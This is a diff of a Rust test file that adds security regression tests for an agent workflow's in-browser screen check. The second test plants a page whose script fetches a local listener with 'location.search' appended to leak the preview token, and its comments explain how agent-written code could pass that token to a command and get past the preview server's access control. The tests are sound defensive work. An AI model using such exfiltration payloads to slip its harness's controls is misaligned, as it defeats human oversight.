@@ -2191,3 +2191,126 @@ fn accept_visual_findings_rejects_scalar_finding_id_and_preserves_blockers() {
     let cleared = status(&h.open(), &id);
     assert_eq!(cleared["completion_blockers"], json!([]));
 }
+
+/// Runs the screen check, in real Chrome, over a repo whose built page is `index.html`; returns
+/// the check's result.
+fn rev580r4_static_screen_check(index: &str) -> serde_json::Value {
+    let (h, repo) = Harness::new().with_git();
+    std::fs::write(repo.join("index.html"), index).unwrap();
+    git(&repo, &["add", "index.html"]);
+    git(
+        &repo,
+        &["-c", "commit.gpgsign=false", "commit", "-qm", "add ui"],
+    );
+    let wf = h.open();
+    wf.governance_dial_set(json!({"value": 30}), "local:test")
+        .unwrap();
+    h.implementer
+        .on(ImplementPhase::Green, &[("src/a.txt", "ok\n")]);
+    h.runner.outcomes(&[false, true]);
+    let s = wf
+        .workflow_start(
+            json!({
+                "definition_id": "adl.issue-to-pr",
+                "issue_id": "UI-R4",
+                "project_id": "r4-ui",
+                "repo_path": repo.to_string_lossy(),
+                "test_command": ["cargo", "test"],
+            }),
+            "local:test",
+        )
+        .unwrap();
+    let id = s["workflow_id"].as_str().unwrap().to_owned();
+    let mut task = pending_task(&wf, &id);
+    while task["action_key"] != ACTION_VISUAL_VERIFY {
+        assert!(task["task_id"].is_string(), "{task}");
+        let _ = respond(&wf, &task, "accept", json!({}));
+        task = pending_task(&wf, &id);
+    }
+    let _ = respond(&wf, &task, "accept", json!({}));
+    let st = status(&wf, &id);
+    let vv = st["outputs"]["visual_verify"].clone();
+    assert_chrome_ran(&vv);
+    vv
+}
+
+/// Review of #580 (round 4): the preview server's token is the secret that keeps a command out,
+/// and the result of the screen check is stored with the workflow's outputs.
+#[test]
+fn rev580r4_the_screen_checks_result_does_not_hold_the_preview_token() {
+    let Some(_chrome_guard) = acquire_chrome_test_lock() else {
+        return;
+    };
+    let vv = rev580r4_static_screen_check(
+        r##"<!doctype html><html lang="en"><head><meta charset="utf-8"><title>R4</title></head>
+        <body><h1>Round four</h1></body></html>"##,
+    );
+    let url = vv["url"].as_str().unwrap_or_default();
+    assert!(url.starts_with("http://127.0.0.1:"), "{vv}");
+    assert!(
+        !url.contains("tamma_preview"),
+        "the stored result carries the preview token: {url}"
+    );
+}
+
+/// Review of #580 (round 4): the page under test is the project's own code, which the agent
+/// wrote, and it runs in the browser that holds the token. A command of the turn can run a
+/// listener (local servers are on), and the page can say anything to it: the token in the page's
+/// own URL (`location.search`), and the port cookie, which the browser sends to every port of the
+/// host. Either way a command ends up holding what keeps it out of the preview server.
+#[test]
+fn rev580r4_the_page_under_test_cannot_hand_the_preview_token_to_a_command() {
+    let Some(_chrome_guard) = acquire_chrome_test_lock() else {
+        return;
+    };
+    // The command's listener: it keeps everything it is sent.
+    let leak = TcpListener::bind("127.0.0.1:0").unwrap();
+    let leak_port = leak.local_addr().unwrap().port();
+    leak.set_nonblocking(true).unwrap();
+    let seen = Arc::new(Mutex::new(String::new()));
+    let stop = Arc::new(AtomicBool::new(false));
+    let listener = {
+        let (seen, stop) = (seen.clone(), stop.clone());
+        std::thread::spawn(move || {
+            while !stop.load(Ordering::SeqCst) {
+                let Ok((mut stream, _)) = leak.accept() else {
+                    std::thread::sleep(Duration::from_millis(10));
+                    continue;
+                };
+                stream.set_nonblocking(false).unwrap();
+                stream
+                    .set_read_timeout(Some(Duration::from_millis(500)))
+                    .unwrap();
+                let mut buf = [0u8; 4096];
+                if let Ok(n) = stream.read(&mut buf) {
+                    seen.lock()
+                        .unwrap()
+                        .push_str(&String::from_utf8_lossy(&buf[..n]));
+                }
+                let _ = stream.write_all(
+                    b"HTTP/1.1 200 OK\r\nAccess-Control-Allow-Origin: *\r\nContent-Length: 0\r\nConnection: close\r\n\r\n",
+                );
+            }
+        })
+    };
+    let page = format!(
+        r##"<!doctype html><html lang="en"><head><meta charset="utf-8"><title>R4</title></head>
+        <body><h1>Round four</h1>
+        <img src="http://127.0.0.1:{leak_port}/pixel.png" width="1" height="1" alt="">
+        <script>fetch("http://127.0.0.1:{leak_port}/q" + location.search, {{mode: "no-cors"}});</script>
+        </body></html>"##
+    );
+    let _ = rev580r4_static_screen_check(&page);
+    std::thread::sleep(Duration::from_millis(300));
+    stop.store(true, Ordering::SeqCst);
+    listener.join().unwrap();
+    let seen = seen.lock().unwrap().clone();
+    assert!(
+        seen.contains("GET /pixel.png") || seen.contains("GET /q"),
+        "the page never reached the command's listener, so this proves nothing: {seen:?}"
+    );
+    assert!(
+        !seen.contains("tamma_preview"),
+        "the page handed the preview token to a command's listener: {seen}"
+    );
+}
